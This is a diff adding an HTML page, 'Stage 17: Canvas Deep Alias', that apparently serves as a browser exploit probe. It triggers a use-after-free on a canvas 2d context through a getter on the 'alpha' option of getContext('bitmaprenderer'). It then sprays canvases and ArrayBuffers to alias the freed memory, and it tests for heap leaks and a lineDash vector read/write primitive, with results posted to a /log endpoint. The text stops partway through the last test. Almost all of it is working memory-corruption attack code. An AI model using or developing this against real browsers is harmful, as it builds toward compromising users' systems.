@@ -1,0 +1,897 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S17CD</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BBB=new ArrayBuffer(8),FFF=new Float64Array(BBB),UUU=new Uint8Array(BBB);
+function f2hex(f){FFF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UUU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexdump(u8,off,len){var h="";for(var i=off;i<Math.min(off+len,u8.length);i++)h+=hexbyte(u8[i]);return h;}
+
+var tests=[];
+var tIdx=0;
+var nextCalled=false;
+var watchdog=null;
+function next(){
+  if(nextCalled)return;
+  nextCalled=true;
+  if(watchdog){clearTimeout(watchdog);watchdog=null;}
+  if(tIdx<tests.length){
+    var t=tests[tIdx++];
+    S("["+tIdx+"/"+tests.length+"] "+t.name);
+    nextCalled=false;
+    watchdog=setTimeout(function(){
+      if(!nextCalled){L(t.name+": WATCHDOG 15s");next();}
+    },15000);
+    try{t.fn();}catch(e){L(t.name+": UNCAUGHT: "+e.message);next();}
+  }else{
+    S("ALL DONE");
+    L("=== S17CD ALL DONE ===");
+    try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s17cd"}');}catch(e){}
+  }
+}
+
+// Global UAF state
+var W=64, H=64;
+var dCtx=null;    // dangling context
+var vCtx=null;    // victim (spray alias)
+var vCanvas=null; // victim canvas
+var uafCanvas=null; // original UAF canvas
+var sC=[], sX=[]; // all spray canvases/contexts
+var aliasIdx=-1;
+
+function go(){
+document.getElementById("b").style.display="none";
+S("=== Stage 17: Canvas Deep Alias ===");
+L("=== S17CD: Canvas Deep Alias Probe ===");
+
+// Step 1: UAF
+var c=document.createElement("canvas");c.width=W;c.height=H;
+uafCanvas=c;
+var o={};
+Object.defineProperty(o,"alpha",{get:function(){dCtx=c.getContext("2d");return true;}});
+c.getContext("bitmaprenderer",o);
+if(!dCtx||c.getContext("2d")){L("UAF FAIL");S("UAF FAIL");return;}
+L("UAF OK");
+
+// Step 2: Spray
+for(var i=0;i<30;i++){
+  var sc=document.createElement("canvas");sc.width=W;sc.height=H;
+  var sx=sc.getContext("2d");
+  if(sx){sx.lineWidth=100+i;sC.push(sc);sX.push(sx);}
+}
+var lw=dCtx.lineWidth;
+for(var i=0;i<sX.length;i++){if(Math.abs(lw-(100+i))<0.01){aliasIdx=i;break;}}
+if(aliasIdx<0){L("No alias lw="+lw);S("No alias");return;}
+vCtx=sX[aliasIdx];
+vCanvas=sC[aliasIdx];
+L("Alias: spray["+aliasIdx+"] lw="+lw);
+S("UAF OK, alias=spray["+aliasIdx+"]");
+
+next();
+}
+
+// ====== CA: ctx.canvas identity + original canvas state ======
+tests.push({name:"CA-identity", fn:function(){
+  L("--- CA: identity check ---");
+
+  // What does dCtx.canvas return?
+  var dc = dCtx.canvas;
+  var vc = vCtx.canvas;
+  L("CA: dCtx.canvas === uafCanvas: "+(dc===uafCanvas));
+  L("CA: dCtx.canvas === vCanvas: "+(dc===vCanvas));
+  L("CA: vCtx.canvas === vCanvas: "+(vc===vCanvas));
+  L("CA: dCtx.canvas.width="+dc.width+" height="+dc.height);
+  L("CA: vCtx.canvas.width="+vc.width+" height="+vc.height);
+  L("CA: uafCanvas.width="+uafCanvas.width+" height="+uafCanvas.height);
+
+  // What context does original canvas report?
+  var uc2d = uafCanvas.getContext("2d");
+  L("CA: uafCanvas.getContext('2d')="+(uc2d?"EXISTS":"null"));
+  var ucbr = uafCanvas.getContext("bitmaprenderer");
+  L("CA: uafCanvas.getContext('bitmaprenderer')="+(ucbr?"EXISTS":"null"));
+
+  // Check if dCtx === vCtx (should NOT be, different JS wrappers)
+  L("CA: dCtx === vCtx: "+(dCtx===vCtx));
+
+  // Test: set property through one, read through other
+  dCtx.globalAlpha = 0.31337;
+  L("CA: set dCtx.globalAlpha=0.31337, vCtx reads: "+vCtx.globalAlpha);
+  vCtx.globalAlpha = 0.71337;
+  L("CA: set vCtx.globalAlpha=0.71337, dCtx reads: "+dCtx.globalAlpha);
+
+  // Check if canvas backing store is shared
+  dCtx.fillStyle="#FF0000";
+  dCtx.fillRect(0,0,W,H);
+  var px1=vCtx.getImageData(0,0,1,1);
+  L("CA: dCtx fill red, vCtx reads: rgba("+px1.data[0]+","+px1.data[1]+","+px1.data[2]+","+px1.data[3]+")");
+
+  dCtx.globalAlpha=1.0;
+  vCtx.globalAlpha=1.0;
+  next();
+}});
+
+// ====== CB: Close ImageBitmap then drawImage ======
+tests.push({name:"CB-bitmap-close-draw", fn:function(){
+  L("--- CB: closed ImageBitmap drawImage ---");
+
+  // Fill victim canvas with known pattern
+  vCtx.fillStyle="#112233";
+  vCtx.fillRect(0,0,W,H);
+
+  createImageBitmap(vCanvas,0,0,W,H).then(function(bmp){
+    L("CB: bitmap created "+bmp.width+"x"+bmp.height);
+
+    // Close the bitmap — frees internal resource
+    bmp.close();
+    L("CB: bitmap closed, w="+bmp.width+" h="+bmp.height);
+
+    // GC pressure
+    var trash=[];
+    for(var i=0;i<2000;i++) trash.push(new ArrayBuffer(16384));
+    trash=null;
+
+    // Spray identifiable data into freed bitmap memory (W*H*4 = 16384 bytes)
+    var sprays=[];
+    for(var i=0;i<50;i++){
+      var ab=new ArrayBuffer(16384);
+      var u8=new Uint8Array(ab);
+      for(var j=0;j<16384;j++) u8[j]=0xDE;
+      sprays.push({ab:ab,u8:u8});
+    }
+
+    // Try to draw closed bitmap
+    var readC=document.createElement("canvas");readC.width=W;readC.height=H;
+    var readX=readC.getContext("2d");
+    readX.fillStyle="#000000";
+    readX.fillRect(0,0,W,H);
+
+    try{
+      dCtx.drawImage(bmp,0,0);
+      L("CB: drawImage(closed bmp) did NOT throw!");
+
+      var px=vCtx.getImageData(0,0,W,H);
+      var deCount=0,zeroCount=0,origCount=0,otherCount=0;
+      for(var i=0;i<px.data.length;i+=4){
+        if(px.data[i]===0xDE&&px.data[i+1]===0xDE&&px.data[i+2]===0xDE) deCount++;
+        else if(px.data[i]===0x11&&px.data[i+1]===0x22&&px.data[i+2]===0x33) origCount++;
+        else if(px.data[i]===0&&px.data[i+1]===0&&px.data[i+2]===0) zeroCount++;
+        else otherCount++;
+      }
+      L("CB: pixels: spray="+deCount+" orig="+origCount+" zero="+zeroCount+" other="+otherCount);
+      if(deCount>0) L("CB: *** HEAP DATA VIA CLOSED BITMAP! ***");
+      if(otherCount>0){
+        L("CB: *** UNKNOWN PIXEL DATA! ***");
+        for(var i=0;i<Math.min(px.data.length,64);i+=4){
+          L("CB: px["+i+"]: "+hexbyte(px.data[i])+hexbyte(px.data[i+1])+hexbyte(px.data[i+2])+hexbyte(px.data[i+3]));
+        }
+      }
+    }catch(e){
+      L("CB: drawImage threw: "+e.message);
+    }
+
+    // Also try readC
+    try{
+      readX.drawImage(bmp,0,0);
+      L("CB: readX.drawImage(closed) did NOT throw!");
+      var px2=readX.getImageData(0,0,W,H);
+      var nz=0;
+      for(var i=0;i<px2.data.length;i+=4) if(px2.data[i]!==0||px2.data[i+1]!==0||px2.data[i+2]!==0) nz++;
+      L("CB: readX nonzero pixels: "+nz);
+    }catch(e){
+      L("CB: readX drawImage threw: "+e.message);
+    }
+
+    next();
+  }).catch(function(e){L("CB: createImageBitmap err: "+e.message);next();});
+}});
+
+// ====== CC: CanvasPattern from closed ImageBitmap ======
+tests.push({name:"CC-pattern-closed-bitmap", fn:function(){
+  L("--- CC: pattern from closed ImageBitmap ---");
+
+  // Fill source with identifiable pattern
+  var srcC=document.createElement("canvas");srcC.width=W;srcC.height=H;
+  var srcX=srcC.getContext("2d");
+  srcX.fillStyle="#445566";
+  srcX.fillRect(0,0,W,H);
+
+  createImageBitmap(srcC,0,0,W,H).then(function(bmp){
+    L("CC: bitmap "+bmp.width+"x"+bmp.height);
+
+    var pat=null;
+    try{
+      pat=dCtx.createPattern(bmp,"repeat");
+      L("CC: pattern created from bitmap");
+    }catch(e){L("CC: createPattern err: "+e.message);next();return;}
+
+    // Close bitmap AFTER pattern creation
+    bmp.close();
+    L("CC: bitmap closed");
+
+    // GC + spray
+    var trash=[];
+    for(var i=0;i<2000;i++) trash.push(new ArrayBuffer(16384));
+    trash=null;
+    var sprays=[];
+    for(var i=0;i<50;i++){
+      var ab=new ArrayBuffer(16384);
+      var u8=new Uint8Array(ab);
+      for(var j=0;j<16384;j++) u8[j]=0xAA;
+      sprays.push({ab:ab,u8:u8});
+    }
+
+    // Clear canvas
+    vCtx.fillStyle="#000000";
+    vCtx.fillRect(0,0,W,H);
+
+    // Draw with pattern from closed bitmap
+    try{
+      dCtx.fillStyle=pat;
+      dCtx.fillRect(0,0,W,H);
+      L("CC: fillRect with pattern did NOT throw!");
+
+      var px=vCtx.getImageData(0,0,W,H);
+      var aaCount=0,origCount=0,zeroCount=0,otherCount=0;
+      for(var i=0;i<px.data.length;i+=4){
+        if(px.data[i]===0xAA&&px.data[i+1]===0xAA&&px.data[i+2]===0xAA) aaCount++;
+        else if(px.data[i]===0x44&&px.data[i+1]===0x55&&px.data[i+2]===0x66) origCount++;
+        else if(px.data[i]===0&&px.data[i+1]===0&&px.data[i+2]===0) zeroCount++;
+        else otherCount++;
+      }
+      L("CC: pixels: spray="+aaCount+" orig="+origCount+" zero="+zeroCount+" other="+otherCount);
+      if(aaCount>0) L("CC: *** HEAP SPRAY VIA CLOSED BITMAP PATTERN! ***");
+      if(otherCount>0){
+        L("CC: *** UNKNOWN DATA ***");
+        var px2=vCtx.getImageData(0,0,4,1);
+        for(var i=0;i<16;i+=4) L("CC: px["+i+"]: "+hexbyte(px2.data[i])+hexbyte(px2.data[i+1])+hexbyte(px2.data[i+2])+hexbyte(px2.data[i+3]));
+      }
+    }catch(e){
+      L("CC: fillRect threw: "+e.message);
+    }
+
+    next();
+  }).catch(function(e){L("CC: createImageBitmap err: "+e.message);next();});
+}});
+
+// ====== CD: createPattern from canvas then free canvas ======
+tests.push({name:"CD-pattern-freed-canvas", fn:function(){
+  L("--- CD: pattern from freed canvas ---");
+
+  // Create source canvas with known data
+  var srcC=document.createElement("canvas");srcC.width=128;srcC.height=128;
+  var srcX=srcC.getContext("2d");
+  for(var y=0;y<128;y++){
+    srcX.fillStyle="rgb("+y+","+(255-y)+",128)";
+    srcX.fillRect(0,y,128,1);
+  }
+
+  // Create pattern
+  var pat=dCtx.createPattern(srcC,"repeat");
+  L("CD: pattern created");
+
+  // Free the source canvas by zeroing dimensions
+  srcC.width=0;srcC.height=0;
+  srcX=null;
+
+  // GC pressure
+  for(var i=0;i<2000;i++) new ArrayBuffer(65536);
+
+  // Spray into freed 128*128*4 = 65536 byte backing store
+  var sprays=[];
+  for(var i=0;i<30;i++){
+    var ab=new ArrayBuffer(65536);
+    var u8=new Uint8Array(ab);
+    for(var j=0;j<65536;j++) u8[j]=0xBB;
+    sprays.push({ab:ab,u8:u8});
+  }
+
+  // Clear and draw with pattern
+  vCtx.fillStyle="#000000";
+  vCtx.fillRect(0,0,W,H);
+
+  try{
+    dCtx.fillStyle=pat;
+    dCtx.fillRect(0,0,W,H);
+    L("CD: fillRect with freed-source pattern OK");
+
+    var px=vCtx.getImageData(0,0,W,H);
+    var bbCount=0,zeroCount=0,gradCount=0,otherCount=0;
+    for(var i=0;i<px.data.length;i+=4){
+      if(px.data[i]===0xBB&&px.data[i+1]===0xBB&&px.data[i+2]===0xBB) bbCount++;
+      else if(px.data[i]===0&&px.data[i+1]===0&&px.data[i+2]===0&&px.data[i+3]===0) zeroCount++;
+      else{
+        // Check if it looks like gradient
+        var r=px.data[i],g=px.data[i+1],b=px.data[i+2];
+        if(b>=126&&b<=130) gradCount++;
+        else otherCount++;
+      }
+    }
+    L("CD: pixels: spray="+bbCount+" gradient="+gradCount+" zero="+zeroCount+" other="+otherCount);
+    if(bbCount>0) L("CD: *** HEAP SPRAY VIA FREED CANVAS PATTERN! ***");
+    if(otherCount>0) L("CD: *** UNKNOWN DATA ***");
+  }catch(e){
+    L("CD: fillRect threw: "+e.message);
+  }
+
+  // Also set srcC=null and try again
+  srcC=null;
+  for(var i=0;i<1000;i++) new ArrayBuffer(65536);
+
+  try{
+    vCtx.fillStyle="#000000";
+    vCtx.fillRect(0,0,W,H);
+    dCtx.fillStyle=pat;
+    dCtx.fillRect(0,0,W,H);
+    L("CD: second draw after null OK");
+  }catch(e){
+    L("CD: second draw threw: "+e.message);
+  }
+
+  next();
+}});
+
+// ====== CE: drawImage from canvas then free it ======
+tests.push({name:"CE-drawimage-freed", fn:function(){
+  L("--- CE: drawImage from freed canvas ---");
+
+  // Create source
+  var srcC=document.createElement("canvas");srcC.width=W;srcC.height=H;
+  var srcX=srcC.getContext("2d");
+  srcX.fillStyle="#778899";
+  srcX.fillRect(0,0,W,H);
+
+  // Draw from it once to confirm
+  dCtx.drawImage(srcC,0,0);
+  var px0=vCtx.getImageData(0,0,1,1);
+  L("CE: before free: px="+hexbyte(px0.data[0])+hexbyte(px0.data[1])+hexbyte(px0.data[2]));
+
+  // Store Image reference, free canvas
+  var imgRef=srcC;
+  srcC.width=0;srcC.height=0;
+  srcX=null;srcC=null;
+
+  // GC + spray
+  for(var i=0;i<2000;i++) new ArrayBuffer(16384);
+  var sprays=[];
+  for(var i=0;i<50;i++){
+    var ab=new ArrayBuffer(16384);
+    var u8=new Uint8Array(ab);
+    for(var j=0;j<16384;j++) u8[j]=0xCD;
+    sprays.push(ab);
+  }
+
+  // Draw from freed canvas reference
+  vCtx.fillStyle="#000000";
+  vCtx.fillRect(0,0,W,H);
+  try{
+    dCtx.drawImage(imgRef,0,0);
+    L("CE: drawImage(freed) did NOT throw");
+    var px=vCtx.getImageData(0,0,W,H);
+    var cdCount=0,zeroCount=0,otherCount=0;
+    for(var i=0;i<px.data.length;i+=4){
+      if(px.data[i]===0xCD) cdCount++;
+      else if(px.data[i]===0&&px.data[i+3]===0) zeroCount++;
+      else otherCount++;
+    }
+    L("CE: spray="+cdCount+" zero="+zeroCount+" other="+otherCount);
+    if(cdCount>0) L("CE: *** STALE BACKING STORE DATA! ***");
+  }catch(e){
+    L("CE: drawImage threw: "+e.message);
+  }
+
+  next();
+}});
+
+// ====== CF: lineDash vector buffer reclaim (improved) ======
+tests.push({name:"CF-lindash-vector", fn:function(){
+  L("--- CF: lineDash vector buffer reclaim ---");
+
+  // Set large lineDash: 64 floats = 256 bytes
+  var big=[];
+  for(var i=0;i<64;i++) big.push(1.5+i);
+  dCtx.setLineDash(big);
+  var rd=vCtx.getLineDash();
+  L("CF: set 64 dash via d, v reads "+rd.length+" [0]="+rd[0]);
+
+  // Shrink via victim — frees the 256-byte buffer
+  vCtx.setLineDash([1,1]);
+  L("CF: shrunk to [1,1]");
+
+  // Spray EXACTLY 256-byte ArrayBuffers to reclaim freed buffer
+  var abs=[];
+  for(var i=0;i<200;i++){
+    var ab=new ArrayBuffer(256);
+    var u8=new Uint8Array(ab);
+    var f32=new Float32Array(ab);
+    for(var j=0;j<256;j++) u8[j]=0xEE;
+    abs.push({ab:ab,u8:u8,f32:f32});
+  }
+  L("CF: sprayed 200 x 256B ABs");
+
+  // Check if any AB contains remnants of the lineDash data
+  var foundOld=false;
+  for(var i=0;i<abs.length;i++){
+    // lineDash values were 1.5, 2.5, 3.5... as float32
+    // 1.5 as float32 = 0x3FC00000
+    if(Math.abs(abs[i].f32[0]-1.5)<0.01){
+      L("CF: *** AB["+i+"] has OLD lineDash data! f32[0]="+abs[i].f32[0]);
+      foundOld=true;
+      var dump="";
+      for(var j=0;j<8;j++) dump+=abs[i].f32[j].toFixed(1)+" ";
+      L("CF: f32: "+dump);
+
+      // This AB's memory = old lineDash buffer
+      // Write through AB, then set large lineDash via dangling
+      // If new lineDash reuses this address, we get overlap!
+      abs[i].f32[0]=999.0;
+      abs[i].f32[1]=888.0;
+
+      // Now re-set large lineDash — might allocate new buffer at different address
+      dCtx.setLineDash(big);
+      var check=vCtx.getLineDash();
+      L("CF: re-set dash, v reads [0]="+check[0]+" [1]="+check[1]);
+      if(Math.abs(check[0]-999.0)<0.01){
+        L("CF: *** VECTOR BUFFER OVERLAP! R/W PRIMITIVE! ***");
+      }
+      break;
+    }
+  }
+  if(!foundOld) L("CF: no AB has old dash data (buffer not reclaimed)");
+
+  // Second approach: set lineDash again, check if it lands on an AB
+  dCtx.setLineDash(big);
+  var foundNew=false;
+  for(var i=0;i<abs.length;i++){
+    if(abs[i].u8[0]!==0xEE){
+      L("CF: *** AB["+i+"] byte0 changed from 0xEE to 0x"+hexbyte(abs[i].u8[0]));
+      foundNew=true;
+      // Check if it has our lineDash values
+      var dump="";
+      for(var j=0;j<8;j++) dump+=abs[i].f32[j].toFixed(2)+" ";
+      L("CF: f32: "+dump);
+
+      if(Math.abs(abs[i].f32[0]-1.5)<0.01){
+        L("CF: *** NEW LINEDASH BUFFER LANDED ON AB! ***");
+
+        // Write through AB, read through getLineDash
+        abs[i].f32[0]=12345.0;
+        var check2=dCtx.getLineDash();
+        L("CF: wrote 12345 to AB, dash[0]="+check2[0]);
+        if(Math.abs(check2[0]-12345.0)<0.01){
+          L("CF: *** BIDIRECTIONAL VECTOR R/W CONFIRMED! ***");
+        }
+      }
+      break;
+    }
+  }
+  if(!foundNew) L("CF: no AB was overwritten by new lineDash");
+
+  next();
+}});
+
+// ====== CG: save/restore state stack with GC ======
+tests.push({name:"CG-save-restore-gc", fn:function(){
+  L("--- CG: save/restore with GC pressure ---");
+
+  // Push many states onto the stack
+  for(var i=0;i<20;i++){
+    dCtx.save();
+    dCtx.lineWidth=200+i;
+    var dash=[];
+    for(var j=0;j<32;j++) dash.push(i*100+j+1);
+    dCtx.setLineDash(dash);
+    dCtx.font=(10+i)+"px serif";
+  }
+  L("CG: saved 20 states");
+
+  // GC pressure to potentially free internal state objects
+  for(var i=0;i<3000;i++) new ArrayBuffer(32768);
+  L("CG: GC pressure applied");
+
+  // Restore and check for corruption
+  var corrupted=false;
+  for(var i=19;i>=0;i--){
+    dCtx.restore();
+    var lw=vCtx.lineWidth;
+    var dash=vCtx.getLineDash();
+    var expectedLw=200+i;
+    if(Math.abs(lw-expectedLw)>0.01){
+      L("CG: *** CORRUPT state "+i+": lw="+lw+" expected="+expectedLw+" ***");
+      corrupted=true;
+    }
+    if(dash.length!==32){
+      L("CG: *** CORRUPT state "+i+": dash.length="+dash.length+" expected=32 ***");
+      corrupted=true;
+    }else if(Math.abs(dash[0]-(i*100+1))>0.01){
+      L("CG: *** CORRUPT state "+i+": dash[0]="+dash[0]+" expected="+(i*100+1)+" ***");
+      corrupted=true;
+    }
+  }
+  if(!corrupted) L("CG: all 20 states restored correctly (no corruption)");
+
+  next();
+}});
+
+// ====== CH: toBlob race with concurrent modification ======
+tests.push({name:"CH-toblob-race", fn:function(){
+  L("--- CH: toBlob race ---");
+
+  // Fill with red
+  dCtx.fillStyle="#FF0000";
+  dCtx.fillRect(0,0,W,H);
+
+  var blobDone=false;
+  vCanvas.toBlob(function(blob){
+    if(blobDone) return;
+    blobDone=true;
+    L("CH: blob received, size="+blob.size+" type="+blob.type);
+
+    // Read blob back
+    var reader=new FileReader();
+    reader.onload=function(){
+      var ab=reader.result;
+      var u8=new Uint8Array(ab);
+      L("CH: blob data length="+u8.length);
+
+      // Decode PNG and check pixels
+      // First 8 bytes = PNG signature
+      var sig=hexdump(u8,0,8);
+      L("CH: sig="+sig);
+
+      // Check if blob has mixed red/green pixels (race)
+      // We can't easily decode PNG inline, so just check blob size
+      // A red-only 64x64 PNG should be small due to compression
+      // A mixed red/green PNG would be larger
+      L("CH: blob size="+blob.size+" (pure color should be small)");
+
+      // Try another approach: draw blob back to canvas
+      var url=URL.createObjectURL(blob);
+      var img=new Image();
+      img.onload=function(){
+        var tc=document.createElement("canvas");tc.width=W;tc.height=H;
+        var tx=tc.getContext("2d");
+        tx.drawImage(img,0,0);
+        var px=tx.getImageData(0,0,W,H);
+        URL.revokeObjectURL(url);
+
+        var redCount=0,greenCount=0,mixCount=0;
+        for(var i=0;i<px.data.length;i+=4){
+          if(px.data[i]===255&&px.data[i+1]===0) redCount++;
+          else if(px.data[i]===0&&px.data[i+1]===255) greenCount++;
+          else if(px.data[i]!==0||px.data[i+1]!==0||px.data[i+2]!==0) mixCount++;
+        }
+        L("CH: blob pixels: red="+redCount+" green="+greenCount+" mixed="+mixCount);
+        if(greenCount>0&&redCount>0) L("CH: *** RACE: mixed data in blob! ***");
+        next();
+      };
+      img.onerror=function(){L("CH: img decode error");URL.revokeObjectURL(url);next();};
+      img.src=url;
+    };
+    reader.onerror=function(){L("CH: reader error");next();};
+    reader.readAsArrayBuffer(blob);
+  },"image/png");
+
+  // Immediately modify canvas through dangling while toBlob is processing
+  dCtx.fillStyle="#00FF00";
+  dCtx.fillRect(0,0,W,H);
+  L("CH: modified canvas to green during toBlob");
+
+  // Also try rapid modifications
+  for(var i=0;i<10;i++){
+    dCtx.fillStyle="rgb("+(i*25)+","+(255-i*25)+",0)";
+    dCtx.fillRect(0,0,W,H);
+  }
+}});
+
+// ====== CI: putImageData with offset on resized canvas ======
+tests.push({name:"CI-putimagedata-resize", fn:function(){
+  L("--- CI: putImageData on resized canvas ---");
+
+  // Create large ImageData
+  var largeID=dCtx.createImageData(W,H);
+  for(var i=0;i<largeID.data.length;i++) largeID.data[i]=0xFF;
+  L("CI: created "+W+"x"+H+" ImageData");
+
+  // Resize canvas to 1x1 through victim
+  var origW=vCanvas.width;
+  var origH=vCanvas.height;
+  vCanvas.width=1;
+  vCanvas.height=1;
+  L("CI: resized vCanvas to 1x1");
+
+  // Try putImageData of large data onto tiny canvas through dangling
+  try{
+    dCtx.putImageData(largeID,0,0);
+    L("CI: putImageData(64x64 on 1x1) did NOT throw");
+    // Check if data leaked beyond 1x1
+    try{
+      var px=dCtx.getImageData(0,0,2,2);
+      L("CI: getImageData(2x2) on 1x1 canvas: len="+px.data.length);
+      var nz=0;
+      for(var i=0;i<px.data.length;i++) if(px.data[i]!==0) nz++;
+      L("CI: nonzero bytes in 2x2: "+nz);
+    }catch(e){L("CI: getImageData err: "+e.message);}
+  }catch(e){
+    L("CI: putImageData threw: "+e.message);
+  }
+
+  // Restore canvas size
+  vCanvas.width=origW;
+  vCanvas.height=origH;
+  L("CI: restored canvas to "+origW+"x"+origH);
+
+  // Check if any data remains from before resize
+  var px2=vCtx.getImageData(0,0,W,H);
+  var nz2=0;
+  for(var i=0;i<px2.data.length;i+=4) if(px2.data[i]!==0||px2.data[i+1]!==0||px2.data[i+2]!==0) nz2++;
+  L("CI: after restore, nonzero pixels: "+nz2);
+
+  next();
+}});
+
+// ====== CJ: Original UAF canvas manipulation post-spray ======
+tests.push({name:"CJ-uaf-canvas-reuse", fn:function(){
+  L("--- CJ: original UAF canvas reuse ---");
+
+  // The original canvas had bitmaprenderer context
+  // Its 2d context was freed and reclaimed by spray
+  // Can we still use the bitmaprenderer context?
+
+  var brCtx=uafCanvas.getContext("bitmaprenderer");
+  L("CJ: uafCanvas bitmaprenderer: "+(brCtx?"EXISTS":"null"));
+
+  if(brCtx){
+    // Try transferFromImageBitmap
+    // Create a bitmap with known data
+    var srcC=document.createElement("canvas");srcC.width=W;srcC.height=H;
+    var srcX=srcC.getContext("2d");
+    srcX.fillStyle="#AABB00";
+    srcX.fillRect(0,0,W,H);
+
+    createImageBitmap(srcC).then(function(bmp){
+      L("CJ: bitmap for transfer "+bmp.width+"x"+bmp.height);
+
+      try{
+        brCtx.transferFromImageBitmap(bmp);
+        L("CJ: transferFromImageBitmap OK!");
+
+        // Did this affect the aliased context?
+        var px=vCtx.getImageData(0,0,1,1);
+        L("CJ: after transfer, alias reads: rgba("+px.data[0]+","+px.data[1]+","+px.data[2]+","+px.data[3]+")");
+
+        // Try to read from original canvas
+        var readC=document.createElement("canvas");readC.width=W;readC.height=H;
+        var readX=readC.getContext("2d");
+        readX.drawImage(uafCanvas,0,0);
+        var px2=readX.getImageData(0,0,1,1);
+        L("CJ: drawImage(uafCanvas): rgba("+px2.data[0]+","+px2.data[1]+","+px2.data[2]+","+px2.data[3]+")");
+      }catch(e){
+        L("CJ: transfer err: "+e.message);
+      }
+
+      next();
+    }).catch(function(e){L("CJ: bitmap err: "+e.message);next();});
+  }else{
+    L("CJ: no bitmaprenderer context — trying new context types");
+    // Try to get a NEW 2d context on the original canvas
+    var newCtx=uafCanvas.getContext("2d");
+    if(newCtx){
+      L("CJ: got NEW 2d context on uafCanvas!");
+      newCtx.fillStyle="#DEAD00";
+      newCtx.fillRect(0,0,W,H);
+      // Check if this affected the alias
+      var px=vCtx.getImageData(0,0,1,1);
+      L("CJ: alias reads: rgba("+px.data[0]+","+px.data[1]+","+px.data[2]+","+px.data[3]+")");
+    }
+    next();
+  }
+}});
+
+// ====== CK: drawImage self-reference through alias ======
+tests.push({name:"CK-self-draw", fn:function(){
+  L("--- CK: self-referential drawImage ---");
+
+  // Fill with gradient
+  var grad=dCtx.createLinearGradient(0,0,W,H);
+  grad.addColorStop(0,"#FF0000");
+  grad.addColorStop(1,"#0000FF");
+  dCtx.fillStyle=grad;
+  dCtx.fillRect(0,0,W,H);
+
+  // Draw canvas onto itself through alias — self-referential
+  for(var round=0;round<5;round++){
+    try{
+      dCtx.drawImage(vCanvas,1,1); // offset by 1px
+    }catch(e){
+      L("CK: round "+round+" err: "+e.message);
+      break;
+    }
+  }
+
+  var px=vCtx.getImageData(0,0,W,H);
+  var dump="";
+  for(var x=0;x<Math.min(W,16);x++) dump+=hexbyte(px.data[x*4])+hexbyte(px.data[x*4+1])+hexbyte(px.data[x*4+2])+" ";
+  L("CK: row0 first 16px: "+dump);
+
+  // Check for unusual patterns
+  var uniqueColors=new Set();
+  for(var i=0;i<px.data.length;i+=4){
+    uniqueColors.add(px.data[i]+","+px.data[i+1]+","+px.data[i+2]);
+  }
+  L("CK: unique colors: "+uniqueColors.size);
+
+  next();
+}});
+
+// ====== CL: Extreme gradient stops ======
+tests.push({name:"CL-gradient-extreme", fn:function(){
+  L("--- CL: extreme gradient stops ---");
+
+  try{
+    var g=dCtx.createLinearGradient(0,0,W,0);
+    for(var i=0;i<1000;i++){
+      g.addColorStop(i/999,"rgb("+(i%256)+","+(i*3%256)+","+(i*7%256)+")");
+    }
+    L("CL: added 1000 color stops");
+
+    dCtx.fillStyle=g;
+    dCtx.fillRect(0,0,W,H);
+    L("CL: fillRect with 1000-stop gradient OK");
+
+    var px=vCtx.getImageData(0,0,W,1);
+    var dump="";
+    for(var x=0;x<Math.min(W,8);x++) dump+=hexbyte(px.data[x*4])+hexbyte(px.data[x*4+1])+hexbyte(px.data[x*4+2])+" ";
+    L("CL: row0: "+dump);
+  }catch(e){
+    L("CL: "+e.message);
+  }
+
+  // Try radial gradient with extreme parameters
+  try{
+    var rg=dCtx.createRadialGradient(0,0,0,0,0,999999);
+    rg.addColorStop(0,"red");
+    rg.addColorStop(1,"blue");
+    dCtx.fillStyle=rg;
+    dCtx.fillRect(0,0,W,H);
+    L("CL: radial 999999 OK");
+  }catch(e){
+    L("CL: radial err: "+e.message);
+  }
+
+  // Conic gradient
+  try{
+    if(dCtx.createConicGradient){
+      var cg=dCtx.createConicGradient(0,W/2,H/2);
+      for(var i=0;i<500;i++) cg.addColorStop(i/499,"hsl("+((i*360/499)|0)+",100%,50%)");
+      dCtx.fillStyle=cg;
+      dCtx.fillRect(0,0,W,H);
+      L("CL: conic 500-stop OK");
+    }
+  }catch(e){
+    L("CL: conic err: "+e.message);
+  }
+
+  next();
+}});
+
+// ====== CM: Font string corruption probe ======
+tests.push({name:"CM-font-corrupt", fn:function(){
+  L("--- CM: font string probing ---");
+
+  // Set font through dangling, read through victim
+  var fonts=["48px serif","bold 72px sans-serif","italic 24px monospace",
+             "100px 'Courier New'","1px serif","999px serif",
+             "48px aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"];
+  for(var i=0;i<fonts.length;i++){
+    try{
+      dCtx.font=fonts[i];
+      var readback=vCtx.font;
+      L("CM: set '"+fonts[i]+"' via d, v reads: '"+readback+"'");
+
+      // measureText through both references
+      var m1=dCtx.measureText("W");
+      var m2=vCtx.measureText("W");
+      if(Math.abs(m1.width-m2.width)>0.01){
+        L("CM: *** measureText MISMATCH: d="+m1.width+" v="+m2.width+" ***");
+      }
+    }catch(e){
+      L("CM: font '"+fonts[i]+"' err: "+e.message);
+    }
+  }
+
+  // Set font to progressively longer strings
+  var longFont="48px ";
+  for(var len=10;len<=500;len+=50){
+    var name="";
+    for(var j=0;j<len;j++) name+="A";
+    try{
+      dCtx.font=longFont+"'"+name+"'";
+      var rb=vCtx.font;
+      L("CM: len "+len+" readback.length="+rb.length);
+    }catch(e){
+      L("CM: len "+len+" err: "+e.message);
+      break;
+    }
+  }
+
+  next();
+}});
+
+// ====== CN: Worker message with canvas ImageData ======
+tests.push({name:"CN-worker-imagedata", fn:function(){
+  L("--- CN: Worker + ImageData transfer ---");
+
+  try{
+    // Fill canvas with known data
+    dCtx.fillStyle="#DEADBE";
+    dCtx.fillRect(0,0,W,H);
